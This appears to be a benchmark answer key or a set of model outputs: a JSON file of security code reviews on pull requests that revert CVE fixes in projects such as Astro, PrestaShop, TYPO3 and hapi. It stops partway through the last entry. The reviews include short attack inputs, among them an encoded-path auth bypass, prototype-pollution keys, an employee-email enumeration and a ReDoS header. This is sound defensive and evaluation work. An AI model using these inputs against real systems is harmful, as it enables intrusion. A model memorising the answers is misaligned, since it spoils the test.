@@ -1,0 +1,1906 @@
+{
+ "revert-cve-2026-44657-mantis-mime-download": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "file_download.php\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The PR deletes the Content-Type neutralization for downloaded attachments (`text/*` forced to `text/plain`, every other non-inline, non-audio/video type forced to `application/octet-stream`). Only the `Content-Disposition` flag is now touched, and only for the short `$t_mime_force_attachment` list. Any other uploaded type is now served with its own MIME type, for example `text/xml`, `application/xhtml+xml` or `text/javascript`. If such a file is delivered inline, which depends on the `$t_show_inline` value set earlier in the script and not visible here, the browser renders or executes it from the tracker's origin. A user who can upload an attachment to an issue can then run script in other users' sessions (stored XSS). Restore the Content-Type override for types that are not in the force-inline list.\n",
+    "start_line": 209,
+    "end_line": 211,
+    "existing_code": "} else if( in_array( $t_mime_type, $t_mime_force_attachment ) ) {\n\t$t_show_inline = false;\n}\n",
+    "improved_code": "} else {\n\t$t_show_inline = $t_show_inline && !in_array( $t_mime_type, $t_mime_force_attachment );\n\t$t_type = explode( '/', $t_mime_type )[0];\n\tif( $t_type == 'text' ) {\n\t\t$t_content_type = 'text/plain';\n\t} elseif( !in_array( $t_type, ['audio', 'video'] ) ) {\n\t\t$t_content_type = 'application/octet-stream';\n\t}\n}\n"
+   },
+   {
+    "relevant_file": "file_download.php\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "`application/javascript` is dropped from `$t_mime_force_attachment` with no replacement. Uploaded JavaScript files are no longer forced to download, and together with the removed Content-Type override they are served as `application/javascript`. This weakens the existing defense against script content being delivered inline from the tracker's origin. Keep the entry in the force-attachment list.\n",
+    "start_line": 198,
+    "end_line": 198,
+    "existing_code": "\t'application/x-shockwave-flash',\n",
+    "improved_code": "\t'application/x-shockwave-flash',\n\t'application/javascript',\n"
+   }
+  ],
+  "security_concerns": "Stored XSS via attachment download: the Content-Type sanitization in `file_download.php` is removed, so user-uploaded files of types such as `text/xml`, `application/xhtml+xml` or `text/javascript` are served with their original MIME type instead of `text/plain` or `application/octet-stream`. When one of them is delivered inline, an attacker who can upload an attachment can run script in a victim's session. `application/javascript` was also removed from the force-attachment list.\n"
+ },
+ "clean-cve-2026-45755-symfony-mailtrap-signature": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No"
+ },
+ "revert-cve-2026-54234-vllm-recovered-token": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "vllm/v1/sample/rejection_sampler.py\n",
+    "issue_header": "Removed Safeguard\n",
+    "issue_content": "The `-inf` masking of out-of-vocabulary lanes is removed from `sample_recovered_tokens_kernel`. Masked loads use `other=0.0`, so padded lanes in the last tile get score 0. The removed comment documented the failure: when all valid entries in the last tile have zero probability (e.g. heavily filtered target probs, with `vocab_size` not a multiple of the block size), the argmax can pick a padded lane and produce `recovered_id >= vocab_size`. That id is returned as a recovered token and later used for embedding lookup, giving an out-of-bounds access or device-side assert. This reverts an existing fix and is unrelated to the aiter lazy-import change in the same PR.\n",
+    "start_line": 924,
+    "end_line": 925,
+    "existing_code": "# Local tile reduction\nscore = prob * inv_q\n",
+    "improved_code": "# Local tile reduction.\n# Mask out-of-vocabulary entries to -inf so they can never win\n# the argmax and produce recovered_id >= vocab_size.\nscore = prob * inv_q\nscore = tl.where(vocab_mask, score, float(\"-inf\"))\n"
+   },
+   {
+    "relevant_file": "vllm/v1/sample/rejection_sampler.py\n",
+    "issue_header": "Removed Safeguard\n",
+    "issue_content": "The final `recovered_id = tl.minimum(recovered_id, vocab_size - 1)` clamp is also removed. It was the last line of defense against an out-of-range recovered token id, so with the `-inf` mask gone nothing bounds the value written to `output_token_ids_ptr`. An id `>= vocab_size` in the last partially-filled tile is stored as-is and can crash the engine downstream.\n",
+    "start_line": 932,
+    "end_line": 932,
+    "existing_code": "tl.store(output_token_ids_ptr + token_idx, recovered_id)\n",
+    "improved_code": "recovered_id = tl.minimum(recovered_id, vocab_size - 1)\ntl.store(output_token_ids_ptr + token_idx, recovered_id)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-cve-2026-104848-piscina-options-proto": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/index.ts\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "`this.options` is now built on `Object.create(null)`, so it has no prototype. Anything that treats it as a normal object, such as `this.options.hasOwnProperty(...)`, `this.options.toString()`, string interpolation of the options, or a `toStrictEqual` comparison against a plain object, now throws or fails. This also applies to callers that read the pool options through a public accessor. Because `Object.create(null)` returns `any`, `Object.assign(...)` is also typed as `any`, so the assignment is no longer type-checked against the declared options type. The old spread produced the same keys and values without these side effects. Nothing in this diff needs a prototype-less object, so unless that is intended, restore the spread.\n",
+    "start_line": 659,
+    "end_line": 664,
+    "existing_code": "this.options = Object.assign(\n  Object.create(null),\n  kDefaultOptions,\n  options,\n  { filename, maxQueue: 0 }\n)\n",
+    "improved_code": "this.options = { ...kDefaultOptions, ...options, filename, maxQueue: 0 }\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-cve-2026-13760-cdk-posix-escape": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-105680-ghost-post-permissions": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "ghost/core/core/server/models/relations/authors.js\n",
+    "issue_header": "Authorization Regression\n",
+    "issue_content": "The destroy branch now only handles `isContributor`; the previous `(isContributor || isAuthor) && isDestroy` handling for Authors was removed. An Author deleting a post now falls through to `hasUserPermission || isPrimaryAuthor()`. If the Author role already has post `destroy` granted at role level (`hasUserPermission` is true), an Author can delete posts they did not write, where the old code always enforced primary-author ownership. The `Boolean(postModel)` guard was also dropped, so a destroy check with no loaded post model calls `isPrimaryAuthor()` on a missing model and may throw instead of denying. The rest of the PR only moves a labs flag, so this looks unintended.\n",
+    "start_line": 432,
+    "end_line": 433,
+    "existing_code": "} else if (isContributor && isDestroy) {\n  hasUserPermission = isPrimaryAuthor();\n",
+    "improved_code": "} else if ((isContributor || isAuthor) && isDestroy) {\n  hasUserPermission = Boolean(postModel) && isPrimaryAuthor();\n"
+   }
+  ],
+  "security_concerns": "Broken access control: the permission check for deleting posts no longer overrides the role-level result for Authors. If the Author role has post `destroy` permission, an Author can delete other users' posts, since the fall-through branch keeps `hasUserPermission` true when the user is not the primary author. Restore the explicit `isAuthor && isDestroy` ownership check."
+ },
+ "revert-cve-2026-63472-vendure-unverified-external-email": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/core/src/service/helpers/external-authentication/external-authentication.service.ts\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The PR removes the `config.verified` guard from `createCustomerAndUser`, along with the `UnverifiedExternalEmailError` class in `errors.ts` and its import. Any existing User with a matching email address is now reused and linked to the external identity whether or not the provider verified the email. An attacker who authenticates through an external provider that does not validate email ownership can present a victim's email address, have their external identity attached to the victim's account, and be logged in as the victim. This reintroduces the account-takeover hole that the removed check was added to close, and the change is unrelated to the dashboard redirect work in the rest of the PR. Restore the guard, the error class and the import.\n",
+    "start_line": 107,
+    "end_line": 108,
+    "existing_code": "if (existingUser) {\n    user = existingUser;\n",
+    "improved_code": "if (existingUser) {\n    // Link only when the external provider has verified ownership of the email address.\n    if (!config.verified) {\n        throw new UnverifiedExternalEmailError();\n    }\n    user = existingUser;\n"
+   },
+   {
+    "relevant_file": "packages/dashboard/src/app/routes/_authenticated/_products/products_.$id_.variants.tsx\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "This page uses a plain `useQuery`, so a failed initial load (network error, 5xx, or a permission error after retries) leaves `productData` undefined with `isFetching` false. The hook treats that as \"not found\" and silently redirects to the products list, so a transient error bounces the user off the page with no error shown. A genuine not-found resolves to `{ product: null }`, so `productData` is defined and the redirect still works if the hook is skipped when `productData` is undefined.\n",
+    "start_line": 183,
+    "end_line": 183,
+    "existing_code": "useRedirectToListOnNotFound(productData?.product, { isFetching });\n",
+    "improved_code": "useRedirectToListOnNotFound(productData?.product, { isFetching, skip: !productData });\n"
+   },
+   {
+    "relevant_file": "packages/dashboard/src/lib/hooks/use-redirect-to-list-on-not-found.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The fallback to `/` is likely never taken. `router.matchRoutes` normally returns at least the root match even when the path matches no route (that match is flagged as not found), so `.length > 0` is always true. If a detail page's first path segment has no list route, the user is redirected to a non-existent path instead of the dashboard root, which contradicts the documented behaviour. This only matters for detail routes whose first segment is not a real list route.\n",
+    "start_line": 61,
+    "end_line": 61,
+    "existing_code": "const target = router.matchRoutes(listPath).length > 0 ? listPath : '/';\n",
+    "improved_code": "const target = router.matchRoutes(listPath).some(match => match.routeId !== '__root__') ? listPath : '/';\n"
+   }
+  ],
+  "security_concerns": "Account takeover: the removed `verified` check in `createCustomerAndUser` lets an unverified external identity be linked to an existing account that has the same email address. An attacker using an external authentication provider that does not verify email ownership can sign in with a victim's email address and gain access to the victim's account. The check, the `UnverifiedExternalEmailError` class and its import should be restored."
+ },
+ "revert-cve-2025-47775-bullfrog-dns-tcp": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "agent/agent.go\n",
+    "issue_header": "Performance\n",
+    "issue_content": "`regexp.MustCompile` runs on every call of `extractDomainFromSRV`, which is invoked for each SRV query and each SRV answer in the DNS packet-processing path. The pattern is a constant, so it is recompiled for every packet. Compile it once at package level.\n",
+    "start_line": 245,
+    "end_line": 251,
+    "existing_code": "func extractDomainFromSRV(domain string) string {\n\t// drop the protocol and transport layer subdomains from the SRV DNS query domain\n\t// only _http._tcp. and _https._tcp are supported for now\n\tregex := `^_http\\._tcp\\.|^_https\\._tcp\\.`\n\tre := regexp.MustCompile(regex)\n\treturn re.ReplaceAllString(domain, \"\")\n}\n",
+    "improved_code": "var srvPrefixRegex = regexp.MustCompile(`^_http\\._tcp\\.|^_https\\._tcp\\.`)\n\nfunc extractDomainFromSRV(domain string) string {\n\t// drop the protocol and transport layer subdomains from the SRV DNS query domain\n\t// only _http._tcp. and _https._tcp are supported for now\n\treturn srvPrefixRegex.ReplaceAllString(domain, \"\")\n}\n"
+   },
+   {
+    "relevant_file": "action/tetragon/connect.yml\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "Removing `127.0.0.53` from the `NotDAddr` exclusions (for both `tcp_connect` and `udp_sendmsg`) stops filtering traffic to the local systemd-resolved stub, and this is unrelated to the SRV change. A TCP DNS connection to the stub (e.g., a retry after a truncated response, plausible with larger SRV answers) will now be emitted by `tcp_connect` and listed as an outbound connection by `getOutboundConnections`, unless the post step filters loopback elsewhere. Every UDP DNS lookup also now emits a `udp_sendmsg` event, but `post.ts` now tracks only `tcp_connect`, so those events only grow the Tetragon log that is parsed line by line. If the stub should still be ignored, keep `127.0.0.53` in the exclusion lists.\n",
+    "start_line": 17,
+    "end_line": 17
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "revert-cve-2022-22143-convict-prototype": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/convict/src/main.js\n",
+    "issue_header": "Prototype Pollution\n",
+    "issue_content": "The new guard only rejects a parent path that is exactly `__proto__`, `constructor` or `prototype`. Nested paths such as `a.__proto__.x`, `constructor.prototype.x` or `__proto__.a.b` give a different `parentKey`, so they pass the check. `walk` then follows `__proto__`/`constructor` like any other key and reaches `Object.prototype`, so `parent[childKey] = v` pollutes it. The removed `FORBIDDEN_KEY_PATHS` check rejected every key starting with `__proto__.`, so this is a regression that reopens prototype pollution whenever untrusted keys reach `set`. Check every path segment instead of only the full parent path.\n",
+    "start_line": 568,
+    "end_line": 571,
+    "existing_code": "if (!(parentKey == '__proto__' || parentKey == 'constructor' || parentKey == 'prototype')) {\n  const parent = walk(this._instance, parentKey, true)\n  parent[childKey] = v\n}\n",
+    "improved_code": "if (!path.concat(childKey).some(p => p === '__proto__' || p === 'constructor' || p === 'prototype')) {\n  const parent = walk(this._instance, parentKey, true)\n  parent[childKey] = v\n}\n"
+   }
+  ],
+  "security_concerns": "Prototype pollution: `set` in `packages/convict/src/main.js` replaces the `FORBIDDEN_KEY_PATHS` prefix check with an exact match on the parent key only. A key like `a.__proto__.isAdmin` or `constructor.prototype.isAdmin` still reaches `Object.prototype` through `walk`, so an attacker who controls keys passed to `config.set()` can inject properties into every object in the process.\n"
+ },
+ "revert-cve-2024-43373-webcrack-bundle-path": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No"
+ },
+ "clean-cve-2025-53002-llamafactory-weights-only": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2025-51586-prestashop-reset-token": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "controllers/admin/AdminLoginController.php\n",
+    "issue_header": "Information Disclosure\n",
+    "issue_content": "The reset-token check was removed. Previously `reset_email` was assigned to the template only when `reset_token` matched `$employee->getValidResetPasswordToken()`. Now any request with `id_employee` set assigns the employee's email as soon as the employee loads. The login page is reachable without authentication, so anyone can request it with `id_employee=1`, `2`, `3`, ... and read the email of every back-office employee from the rendered reset form. This also reveals which employee IDs exist. The email should only be exposed when the supplied token is the employee's valid reset token.\n",
+    "start_line": 164,
+    "end_line": 170,
+    "existing_code": "if ($id_employee = Tools::getValue('id_employee')) {\n    $this->context->smarty->assign('id_employee', $id_employee);\n    $employee = new Employee($id_employee);\n    if (Validate::isLoadedObject($employee)) {\n        $this->context->smarty->assign('reset_email', $employee->email);\n    }\n}\n",
+    "improved_code": "if ($id_employee = Tools::getValue('id_employee')) {\n    $this->context->smarty->assign('id_employee', $id_employee);\n    $employee = new Employee($id_employee);\n    $valid_reset_token = $employee->getValidResetPasswordToken();\n    if ($reset_token && $valid_reset_token !== false && $valid_reset_token === $reset_token) {\n        $this->context->smarty->assign('reset_email', $employee->email);\n    }\n}\n"
+   },
+   {
+    "relevant_file": "admin-dev/themes/new-theme/js/pages/order/order-shipping-manager.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`select2('destroy')` is called without checking that Select2 is already attached to the element. In Select2 4.x, calling a method on an element that is not initialized logs an error and then throws a `TypeError`. This happens if the constructor runs before the global Select2 initialization, or if this select is not Select2-enabled. The exception would escape the `OrderShippingManager` constructor and could stop the rest of the order page initialization. It is a no-op only when the select is absent from the DOM. Guard the destroy call with a check for existing Select2 data.\n",
+    "start_line": 50,
+    "end_line": 52,
+    "existing_code": "$select.select2('destroy').select2({\n  dropdownParent: $modal,\n});\n",
+    "improved_code": "if ($select.data('select2')) {\n  $select.select2('destroy');\n}\n$select.select2({\n  dropdownParent: $modal,\n});\n"
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: in `AdminLoginController`, the `reset_email` template variable is now assigned for any `id_employee` passed in the query string, without validating `reset_token` against `getValidResetPasswordToken()`. An unauthenticated visitor can enumerate employee IDs (for example `?id_employee=1`, `2`, ...) and collect back-office employee email addresses from the login page, which makes targeted phishing or password-guessing easier. Restore the token validation before exposing the email."
+ },
+ "revert-cve-2026-4208-typo3-mfa-mail-empty-code": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "Classes/Mfa/MailProvider.php\n",
+    "issue_header": "Authentication Bypass\n",
+    "issue_content": "The guard that rejected an empty submitted code or an empty/missing stored `authCode` was removed. If the stored `authCode` is an empty string, an empty (or omitted) `authCode` request parameter now compares equal under `!==` and `verify` proceeds as a successful verification. Stored values of `''` exist for every provider created by the previous setup code, which seeded `'authCode' => ''`, and for any path that clears the code. An attacker who passes the first factor can submit an empty code and skip MFA for those users. For providers activated after this PR the key is absent, so the direct `$properties['authCode']` read also raises an undefined array key warning on PHP 8. Restore the empty checks and read the code with a `?? ''` default.\n",
+    "start_line": 114,
+    "end_line": 114,
+    "existing_code": "if ($authCodeInput !== $properties['authCode']) {\n",
+    "improved_code": "$authCode = (string)($properties['authCode'] ?? '');\nif ($authCodeInput === '' || $authCode === '') {\n    // Cannot verify when authCode was not saved or passed empty\n    return false;\n}\n\nif ($authCodeInput !== $authCode) {\n"
+   },
+   {
+    "relevant_file": "Classes/Mfa/MailProvider.php\n",
+    "issue_header": "Brute-force Protection\n",
+    "issue_content": "The code is no longer invalidated once the failed-attempt counter reaches `getMaxAttempts()`. The counter is still incremented, but nothing in the visible `verify` path acts on it. Unless `isLocked()` independently enforces the limit, an attacker who has the first factor can keep guessing the short numeric code until it matches. The old reset only worked together with the removed empty-code guard (see the previous issue), so restore both.\n",
+    "start_line": 116,
+    "end_line": 117,
+    "existing_code": "$properties['attempts']++;\n$propertyManager->updateProperties($properties);\n",
+    "improved_code": "$properties['attempts']++;\nif ($properties['attempts'] >= $this->getMaxAttempts()) {\n    // Invalidate the code after too many failed attempts\n    $properties['authCode'] = '';\n}\n$propertyManager->updateProperties($properties);\n"
+   }
+  ],
+  "security_concerns": "Authentication bypass / weakened brute-force protection: `verify` no longer rejects an empty submitted code or an empty stored `authCode`. If the stored `authCode` is `''`, as for providers created by the previous setup code, sending an empty `authCode` makes the strict comparison succeed and skips the second factor. The authCode is also no longer cleared after the maximum number of failed attempts, so repeated guessing is limited only if `isLocked()` enforces the limit on its own.\n"
+ },
+ "revert-cve-2021-32074-vault-action-mask": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/action.js\n",
+    "issue_header": "Secret Masking Regression\n",
+    "issue_content": "The per-line masking of retrieved secrets was replaced by a single `add-mask` call on the whole `value`. For multi-line secrets (PEM keys, certificates, JSON blobs, multi-line passwords) this registers one multi-line string, but later steps print their output line by line. A single line of the secret echoed by a subsequent step (for example a `cat`, a verbose tool or an error message) may therefore not be redacted and would appear in clear text in the workflow logs. A value with a trailing newline or CRLF line endings has the same problem, because the mask then includes the newline and never matches a printed line. Empty values are now also sent to `add-mask`, which the runner rejects with a warning; the old code skipped empty lines. Keep masking each non-empty line separately.\n",
+    "start_line": 81,
+    "end_line": 81,
+    "existing_code": "command.issue('add-mask', value);\n",
+    "improved_code": "for (const line of value.replace(/\\r/g, '').split('\\n')) {\n    if (line.length > 0) {\n        command.issue('add-mask', line);\n    }\n}\n"
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: `src/action.js` no longer masks each line of a retrieved secret. Multi-line secret values (private keys, certificates, JSON credentials) can be printed unredacted in workflow logs by later steps that output individual lines, or whenever the value has a trailing newline or CRLF line endings."
+ },
+ "revert-cve-2025-66202-astro-middleware-decode": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/astro/src/core/render-context.ts\n",
+    "issue_header": "Auth Bypass\n",
+    "issue_content": "The context URL is now built with a plain `new URL(request.url)`, so the pathname normalization (`decodeURI` followed by re-assigning `url.pathname`) is gone. `Astro.url.pathname` and `context.url.pathname` keep percent-encoded ordinary characters, while route matching uses the decoded `pathname`. A request to `/%61dmin` still reaches the `/admin` route, but a middleware check such as `context.url.pathname.startsWith('/admin')` sees `/%61dmin` and skips the auth logic. Restore the `RenderContext.#createNormalizedUrl` helper removed in this PR and use it here.\n",
+    "start_line": 64,
+    "end_line": 64,
+    "existing_code": "\t\tprotected url = new URL(request.url),\n",
+    "improved_code": "\t\tprotected url = RenderContext.#createNormalizedUrl(request.url),\n"
+   },
+   {
+    "relevant_file": "packages/astro/src/core/render-context.ts\n",
+    "issue_header": "Auth Bypass\n",
+    "issue_content": "After a rewrite, `this.url` is rebuilt from the rewritten request with a plain `new URL(...)`, so it is not normalized. A middleware that runs after `rewrite()` and checks `context.url.pathname` sees the encoded form (for example `/%61dmin`), while `this.pathname` and the matched route use the decoded form. Use the normalizing helper here as well.\n",
+    "start_line": 220,
+    "end_line": 220,
+    "existing_code": "\t\t\t\tthis.url = new URL(this.request.url);\n",
+    "improved_code": "\t\t\t\tthis.url = RenderContext.#createNormalizedUrl(this.request.url);\n"
+   },
+   {
+    "relevant_file": "packages/astro/src/core/render-context.ts\n",
+    "issue_header": "Auth Bypass\n",
+    "issue_content": "The second place that resets `this.url` after copying the request has the same problem. It reintroduces an un-normalized URL, so the pathname seen by middleware and endpoints can differ from the decoded pathname used for routing. It should use the normalizing helper too.\n",
+    "start_line": 365,
+    "end_line": 365,
+    "existing_code": "\t\tthis.url = new URL(this.request.url);\n",
+    "improved_code": "\t\tthis.url = RenderContext.#createNormalizedUrl(this.request.url);\n"
+   },
+   {
+    "relevant_file": "packages/astro/src/vite-plugin-astro-server/request.ts\n",
+    "issue_header": "Auth Bypass\n",
+    "issue_content": "The dev server no longer decodes the pathname before passing the URL to SSR, although `pathname` used for route matching is still decoded with `decodeURI`. In `astro dev`, `/%61dmin` therefore matches the `/admin` route while `url.pathname` keeps `%61`, so a middleware path check can be bypassed. The decode is safe to restore because an invalid URI is already rejected by the base middleware, as the comment above notes.\n",
+    "start_line": 44,
+    "end_line": 44,
+    "existing_code": "\turl.pathname = removeTrailingForwardSlash(config.base) + url.pathname;\n",
+    "improved_code": "\turl.pathname = removeTrailingForwardSlash(config.base) + decodeURI(url.pathname);\n"
+   }
+  ],
+  "security_concerns": "Authorization bypass: the PR removes the URL pathname normalization in `RenderContext` (constructor and both rewrite paths) and in the dev server request handler. Routing still matches on the decoded `pathname`, but `context.url.pathname` and `Astro.url.pathname` are left percent-encoded. A request such as `/%61dmin` reaches the `/admin` route while middleware checks like `context.url.pathname.startsWith('/admin')` do not match, so path-based authentication or authorization in middleware can be skipped."
+ },
+ "revert-cve-2021-32633-zope-underscore-traversal": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Products/PageTemplates/Expressions.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The check that rejects names starting with `_` in `boboAwareZopeTraverse` was removed entirely, not just the deprecated `_` warning. `restrictedTraverse` still rejects such names for `ITraversable` objects, but any other object reached in a path expression goes through `traversePathElement`, which falls back to plain `getattr`/item lookup. A path like `some_dict/__class__` or `obj/_private` on a non-OFS object now resolves instead of raising `NotFound`, exposing private and dunder attributes to template authors. Restore the guard (the `_` deprecation warning can stay until Zope 6) and re-add the removed `import warnings`.\n",
+    "start_line": 76,
+    "end_line": 77,
+    "existing_code": "name = path_items.pop()\nif OFS.interfaces.ITraversable.providedBy(object):\n",
+    "improved_code": "name = path_items.pop()\n\nif name == '_':\n    warnings.warn('Traversing to the name `_` is deprecated '\n                  'and will be removed in Zope 6.',\n                  DeprecationWarning)\nelif name.startswith('_'):\n    raise NotFound(name)\n\nif OFS.interfaces.ITraversable.providedBy(object):\n"
+   },
+   {
+    "relevant_file": "src/Products/PageTemplates/expression.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The same underscore-name guard was removed from the Chameleon `BoboAwareZopeTraverse.traverse`. For bases that are not `ITraversable`, `traversePathElement` is now called for every name, so private and dunder names such as `__class__` are no longer rejected with `NotFound` in Chameleon-rendered path expressions. Restore the check (and the `import warnings` removed at the top of the file).\n",
+    "start_line": 63,
+    "end_line": 64,
+    "existing_code": "name = path_items.pop()\nif ITraversable.providedBy(base):\n",
+    "improved_code": "name = path_items.pop()\n\nif name == '_':\n    warnings.warn('Traversing to the name `_` is deprecated '\n                  'and will be removed in Zope 6.',\n                  DeprecationWarning)\nelif name.startswith('_'):\n    raise NotFound(name)\n\nif ITraversable.providedBy(base):\n"
+   },
+   {
+    "relevant_file": "src/Products/PageTemplates/expression.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The traversal call now reads `cls.traverseMethod`, but the removed line used `cls.traverse_method`, and no hunk in this diff renames the class attribute definition. Unless the attribute is defined under the new name elsewhere, every path expression that hits an `ITraversable` object raises `AttributeError` (`BoboAwareZopeTraverse` has no attribute `traverseMethod`), which breaks Chameleon template rendering.\n",
+    "start_line": 65,
+    "end_line": 65,
+    "existing_code": "base = getattr(base, cls.traverseMethod)(name)\n",
+    "improved_code": "base = getattr(base, cls.traverse_method)(name)\n"
+   }
+  ],
+  "security_concerns": "Access control bypass: removing the `name.startswith('_')` check from both `boboAwareZopeTraverse` (`Expressions.py`) and `BoboAwareZopeTraverse.traverse` (`expression.py`) lets path expressions traverse underscore-prefixed and dunder names on objects that are not `ITraversable` (for example `mydict/__class__`), because `traversePathElement` falls back to plain `getattr`. This can expose private attributes and module globals to users who can author restricted templates.\n"
+ },
+ "clean-cve-2026-68921-dicebear-svg-escape": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/@dicebear/converter/src/utils/svg.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`getMetadata` uses a default `XMLParser`, which converts purely numeric tag text (for example `<dc:title>2024</dc:title>` or `<dc:creator>1984</dc:creator>`) into a JS `number`. `sanitizeMetadataValue` only accepts strings, so these values now silently become `undefined`. Before this PR the value was passed through. This only affects values that look numeric, but they are lost with no warning. Convert numbers to strings before the type check.\n",
+    "start_line": 46,
+    "end_line": 48,
+    "existing_code": "if (typeof value !== 'string' || value.length === 0) {\n  return undefined;\n}\n",
+    "improved_code": "if (typeof value === 'number') {\n  value = String(value);\n}\n\nif (typeof value !== 'string' || value.length === 0) {\n  return undefined;\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-48022-wreck-origin-redirect": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/index.js\n",
+    "issue_header": "Credential Leak\n",
+    "issue_content": "The redirect check was weakened from comparing `origin` (scheme + host + port) to comparing only `hostname`. Sensitive headers listed in `internals.sensitiveCrossHostHeaders` (e.g. `authorization`, `cookie`) are now kept when a redirect keeps the same hostname but changes the scheme or port. For example, a request to `https://example.com` that is redirected to `http://example.com` (a downgrade) now sends the credentials in plaintext. A redirect to `https://example.com:8443`, which can be a different service on the same host, now receives them as well. This is a regression of the earlier cross-origin protection. The original `origin` comparison should be kept, and the comment above it should be restored to match.\n",
+    "start_line": 255,
+    "end_line": 255,
+    "existing_code": "if (uri.hostname !== parsedLocation.hostname) {\n",
+    "improved_code": "if (uri.origin !== parsedLocation.origin) {\n"
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: with the `hostname`-only comparison, credential headers such as `authorization` and `cookie` are no longer stripped when a redirect changes the scheme or port on the same host. A redirect from `https://host` to `http://host` sends them unencrypted. A redirect to a different port on the same host can send them to another service. An attacker who controls a `Location` response header, or who can run a service on another port of that host, could capture the credentials.\n"
+ },
+ "revert-cve-2026-119202-hapi-content-disposition": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/index.js\n",
+    "issue_header": "ReDoS Regression\n",
+    "issue_content": "Removing the trailing `|[^\\=\\*\\s]+` alternative from the global regex reintroduces quadratic backtracking. The removed comment explained that this alternative consumes a name that is not followed by `=`. Without it, a long run of name characters with no `=` fails at `\\=`, backtracks through every shorter length, and the global scan then retries from each following start position. A header such as `form-data; aaaa...` with tens of KB of non-whitespace characters and no `=` makes `parameters.replace(...)` take O(n^2) time and block the event loop. The header is attacker-controlled in multipart uploads, so one request can stall the server. To fix it, restore the alternative and also restore the `if ($1 === undefined) { return; }` guard in the replace callback, because `$1` is `undefined` when that alternative matches.\n",
+    "start_line": 96,
+    "end_line": 96,
+    "existing_code": "internals.contentDispositionParamRegex = /([^\\=\\*\\s]+)(\\*)?\\s*\\=\\s*(?:([^;'\"\\s]+\\'[\\w-]*\\'[^;\\s]+)|(?:\\\"([^\"]*)\\\")|([^;\\s]*))/g;\n",
+    "improved_code": "internals.contentDispositionParamRegex = /([^\\=\\*\\s]+)(\\*)?\\s*\\=\\s*(?:([^;'\"\\s]+\\'[\\w-]*\\'[^;\\s]+)|(?:\\\"([^\"]*)\\\")|([^;\\s]*))|[^\\=\\*\\s]+/g;\n"
+   }
+  ],
+  "security_concerns": "Denial of service (ReDoS): the regex change in `lib/index.js` lets an attacker-controlled `Content-Disposition` header containing a long run of name characters with no `=` (for example `form-data; ` followed by tens of KB of `a`) cause quadratic regex backtracking. This blocks the Node.js event loop, and a single multipart request can make the service unresponsive.\n"
+ },
+ "revert-cve-2026-32763-kysely-json-path-key": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/query-compiler/default-query-compiler.ts\n",
+    "issue_header": "SQL Injection\n",
